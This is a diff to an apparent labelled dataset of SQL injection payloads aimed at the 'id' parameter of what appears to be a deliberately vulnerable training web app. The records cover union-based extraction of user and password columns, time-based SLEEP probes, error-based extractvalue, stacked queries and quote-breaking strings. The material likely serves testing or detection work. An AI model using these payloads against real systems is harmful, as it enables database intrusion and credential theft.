@@ -8,3 +8,9 @@
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT user, password FROM users-- ", "decoded": "0' UNION SELECT user, password FROM users-- ", "family": "union", "extra": {"Submit": "Submit"}}
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(2)-- ", "decoded": "1' AND SLEEP(2)-- ", "family": "time", "extra": {"Submit": "Submit"}}
 {"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1'; SELECT SLEEP(1)-- ", "decoded": "1'; SELECT SLEEP(1)-- ", "family": "stacked", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1'#", "decoded": "1'#", "family": "quote_break", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1')-- ", "decoded": "1')-- ", "family": "quote_break", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "1'; SELECT SLEEP(1)-- ", "decoded": "1'; SELECT SLEEP(1)-- ", "family": "stacked", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "1'#", "decoded": "1'#", "family": "quote_break", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli_blind/", "method": "GET", "location": "query", "param": "id", "raw": "1')-- ", "decoded": "1')-- ", "family": "quote_break", "extra": {"Submit": "Submit"}}
